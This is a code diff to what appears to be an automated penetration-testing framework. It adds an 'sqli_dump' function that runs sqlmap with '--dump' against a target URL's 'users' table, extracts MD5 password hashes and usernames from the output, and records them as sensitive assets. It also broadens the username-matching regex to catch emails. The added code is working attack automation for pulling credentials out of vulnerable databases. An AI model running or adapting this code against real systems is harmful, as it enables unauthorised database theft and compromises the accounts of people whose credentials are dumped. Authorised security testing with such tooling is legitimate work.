@@ -80,6 +80,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "content_discovery": content_discovery,
         "vuln_scan": vuln_scan,
         "sqli_test": sqli_test,
+        "sqli_dump": sqli_dump,
         "cmd_injection_test": cmd_injection_test,
         "xss_test": xss_test,
         "ssti_test": ssti_test,
@@ -689,7 +690,8 @@ def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         dbms = match.group(1).strip()
     if vulnerable:
         value = {"type": "sqli", "url": url, "parameter": parameter, "dbms": dbms,
-                 "severity": "high", "evidence": "sqlmap reported an injectable parameter"}
+                 "data": data or "", "severity": "high",
+                 "evidence": "sqlmap reported an injectable parameter"}
         result.assets.append(AssetCandidate("vulnerability", f"sqli:{url}:{parameter or 'parameter'}", value))
         result.facts.append(IntentFact("sqli.confirmed", value, "sqli_test"))
         result.summary = f"SQL injection confirmed on {url}" + (f" parameter {parameter}" if parameter else "")
@@ -708,6 +710,44 @@ def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         result.summary += "; type-juggling authentication bypass confirmed"
     result.artifacts = {"vulnerable": vulnerable, "parameter": parameter, "dbms": dbms,
                         "type_juggling": juggle_confirmed is not None}
+    return result
+
+
+def sqli_dump(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    host = urlparse(url).hostname or url
+    data = intent.payload.get("data")
+    table = (intent.payload.get("table") or "users").strip()
+    limit = int(intent.payload.get("limit", 20))
+    technique = intent.payload.get("technique") or ctx.app.config.offensive.sqli.technique
+    level = ctx.app.config.offensive.sqli.level
+    risk = ctx.app.config.offensive.sqli.risk
+    argv = ["-u", url, "--batch", f"--data={data}", "--dump", "-T", table,
+            f"--technique={technique}", f"--level={level}", f"--risk={risk}",
+            f"--stop={limit}", "--threads=1", "--timeout=10", "--retries=1",
+            "--output-dir", str(out / "sqlmap")]
+    cookie = _cookie(ctx, host)
+    if cookie:
+        argv += ["--cookie", cookie]
+    cmd = Command(label="sqli_dump", tool="sqlmap", argv=argv, targets=[host],
+                  timeout=ctx.app.config.offensive.timeouts.get("sqli_dump", 300))
+    result = ctx.run(cmd, out_dir=out)
+    if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+        return result
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    hashes = _extract_hashes(text)
+    for rec in hashes:
+        result.assets.append(AssetCandidate("hash", f"hash:md5:{rec['username'] or '?'}",
+                                            {"kind": "md5", "username": rec["username"], "hash": rec["hash"],
+                                             "host": host, "source": "sqli_dump"}, sensitive=True))
+    result.status = "ok"
+    result.sensitive = bool(hashes)
+    result.facts.append(IntentFact("sqli.dump", {"url": url, "table": table, "hashes": len(hashes)}, "sqli_dump"))
+    result.summary = f"SQLi dump of {table} on {url}: {len(hashes)} hash(es) extracted"
+    result.artifacts = {"vulnerable": True, "table": table, "hashes": len(hashes)}
     return result
 
 
@@ -1392,7 +1432,7 @@ def _extract_hashes(text: str) -> list[dict]:
         seen.add(h)
         window = text[max(0, m.start() - 120):m.start()]
         user = None
-        for um in re.finditer(r"(?i)(?:username|user|name|login)[\"']?\s*[:=]\s*[\"']?([A-Za-z0-9._@\-]{1,64})[\"']?", window):
+        for um in re.finditer(r"(?i)(?:username|user|email|name|login)[\"']?\s*[:=]\s*[\"']?([A-Za-z0-9._@\-]{1,64})[\"']?", window):
             user = um.group(1)
         out.append({"username": user, "hash": h})
     return out
